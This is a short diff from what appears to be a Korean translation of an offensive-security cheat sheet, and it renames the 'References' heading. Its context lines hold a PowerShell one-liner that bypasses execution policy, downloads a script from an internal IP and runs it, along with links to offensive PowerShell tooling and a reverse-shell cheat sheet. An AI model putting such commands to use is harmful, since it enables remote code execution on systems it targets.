@@ -555,7 +555,7 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
 [WinPWN](https://github.com/SecureThisShit/WinPwn) 일부 offensive PS 모듈과 proxy detection 기능이 있는 PS 콘솔 (IEX).<sup>[[25]](#references)</sup>
 
-## References
+## <span class="translation-source-anchor" id="references"></span>참고 자료
 
 - [1] [Reverse Shell 치트 시트: PHP, ASP, Netcat, Bash 및 Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
 - [2] [Arno0x의 GitHub Gists](https://gist.github.com/Arno0x)
